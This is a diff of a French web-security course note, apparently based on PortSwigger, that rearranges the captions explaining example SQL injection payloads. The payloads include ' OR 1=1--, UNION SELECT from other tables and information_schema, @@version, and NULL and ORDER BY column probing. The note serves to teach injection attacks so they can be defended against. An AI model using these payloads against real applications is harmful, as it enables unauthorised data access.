@@ -61,19 +61,21 @@ source : [portswigger](https://portswigger.net/web-security/sql-injection)
 
 ### 🚫 Exemples de payload(s) dangereux
 
+> Modification du comportement de la requête ce qui peut conduire à un résultat plus conséquent en terme de données 
+
 `' OR 1=1--` : permet de forcer une clause `WHERE` à Vrai (`OR 1=1`) et commente la suite `--`
 
-> Modification du comportement de la requête ce qui peut conduire à un résultat plus conséquent en terme de données 
+> Le mot clé `UNION` permet d'exécuter un SELECT additionnel et de concaténer le résultat à la celui de la requête initiale. Attention, le nombre de champ projetés dans chacun des SELECT doit être identique. 
 
 `' UNION SELECT nom_champ1, nom_chammp2 FROM autre_table--` : permet de récupérer des données provenant d'une autre table
  
-> Le mot clé `UNION` permet d'exécuter un SELECT additionnel et de concaténer le résultat à la celui de la requête initiale. Attention, le nombre de champ projetés dans chacun des SELECT doit être identique. 
+> Etude de la base de données système
 
 `' UNION SELECT * FROM information_schema.tables` : cette autre table peut correspondre à une table système (dépend du SGBD)
 
 `' UNION SELECT @@version--` : version de la base de données en MySQL
 
-> Etude de la base de données système
+> Pour déterminer le nombre de colonnes requises
 
 `' UNION SELECT '1'--` 
 
@@ -82,9 +84,8 @@ source : [portswigger](https://portswigger.net/web-security/sql-injection)
 `' UNION SELECT NULL,NULL,NULL--`
 
 `etc.`
-> Pour déterminer le nombre de colonnes requises
- 
-ou avec `ORDER BY`
+
+ou avec `ORDER BY`:
 
 `' ORDER BY 1--`
 
